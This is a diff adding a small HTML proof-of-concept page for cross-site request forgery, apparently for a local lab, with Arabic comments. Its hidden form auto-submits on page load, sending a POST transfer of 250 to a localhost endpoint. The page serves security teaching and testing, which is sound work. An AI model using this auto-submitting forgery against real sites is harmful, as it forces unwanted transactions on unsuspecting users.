@@ -1,0 +1,18 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <title>CSRF PoC - Lab Demonstration</title>
+</head>
+<body>
+    <h3>Testing Cross-Site Request Forgery (Local Lab)</h3>
+    <!-- نموذج مخفي يرسل طلب POST تلقائياً إلى مسار التحويل في المختبر -->
+    <form id="csrfForm" action="http://localhost:8080/transfer" method="POST">
+        <input type="hidden" name="amount" value="250" />
+    </form>
+
+    <script>
+        // إرسال النموذج تلقائياً بمجرد تحميل الصفحة
+        document.getElementById('csrfForm').submit();
+    </script>
+</body>
+</html>
